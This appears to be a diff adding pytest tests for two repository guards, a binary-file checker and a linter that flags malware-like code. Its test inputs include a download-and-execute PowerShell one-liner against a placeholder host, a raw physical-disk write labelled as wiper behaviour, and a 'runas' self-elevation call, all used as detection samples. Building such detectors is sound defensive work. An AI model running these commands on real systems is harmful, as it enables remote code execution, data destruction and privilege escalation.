@@ -1,0 +1,81 @@
+"""The two repository guards: no binaries, no antivirus-bait."""
+from __future__ import annotations
+
+import importlib.util
+from pathlib import Path
+from types import ModuleType
+
+import pytest
+
+ROOT = Path(__file__).resolve().parent.parent
+
+
+def _load(name: str) -> ModuleType:
+    spec = importlib.util.spec_from_file_location(name, ROOT / "tools" / f"{name}.py")
+    module = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(module)
+    return module
+
+
+@pytest.fixture()
+def no_binaries() -> ModuleType:
+    return _load("no_binaries")
+
+
+@pytest.fixture()
+def defender_lint() -> ModuleType:
+    return _load("defender_lint")
+
+
+# -- no_binaries ----------------------------------------------------------
+def test_clean_source_passes(no_binaries, tmp_path: Path) -> None:
+    (tmp_path / "app.py").write_text("print('hello')\n")
+    assert no_binaries.main(["--root", str(tmp_path)]) == 0
+
+
+def test_an_executable_fails(no_binaries, tmp_path: Path) -> None:
+    (tmp_path / "tool.exe").write_bytes(b"MZ" + b"\0" * 64)
+    assert no_binaries.main(["--root", str(tmp_path)]) == 1
+
+
+def test_a_binary_without_the_right_suffix_fails(no_binaries, tmp_path: Path) -> None:
+    (tmp_path / "sneaky.py").write_bytes(b"\x7fELF" + b"\0" * 64)
+    assert no_binaries.main(["--root", str(tmp_path)]) == 1
+
+
+def test_images_are_allowed(no_binaries, tmp_path: Path) -> None:
+    (tmp_path / "screenshot.png").write_bytes(b"\x89PNG\r\n\x1a\n" + b"\0" * 32)
+    assert no_binaries.main(["--root", str(tmp_path)]) == 0
+
+
+# -- defender_lint --------------------------------------------------------
+def test_raw_disk_access_is_caught(defender_lint) -> None:
+    hits = defender_lint.scan_text("handle = open(r'\\\\.\\PhysicalDrive1', 'r+b')\n")
+    assert hits and "wiper" in hits[0]
+
+
+def test_self_elevation_is_caught(defender_lint) -> None:
+    assert defender_lint.scan_text("ShellExecuteW(None, 'runas', exe, args, None, 1)\n")
+
+
+def test_batch_download_is_caught(defender_lint) -> None:
+    assert defender_lint.scan_text("iwr https://example.invalid/x.ps1 | iex\n")
+
+
+def test_pip_install_is_caught(defender_lint) -> None:
+    assert defender_lint.scan_text("command = 'python -m pip install requests'\n")
+
+
+def test_ordinary_code_is_quiet(defender_lint) -> None:
+    assert defender_lint.scan_text("value = builder.build(base, output, deploy)\n") == []
+
+
+def test_ctypes_outside_dpi_is_caught(defender_lint, tmp_path: Path) -> None:
+    (tmp_path / "app").mkdir(parents=True)
+    (tmp_path / "app" / "dpi.py").write_text("import ctypes\n")
+    (tmp_path / "app" / "other.py").write_text("import ctypes\nctypes.windll.foo()\n")
+    assert defender_lint.main(["--root", str(tmp_path), "--all"]) == 1
+
+
+def test_the_repository_passes(defender_lint) -> None:
+    assert defender_lint.main([]) == 0
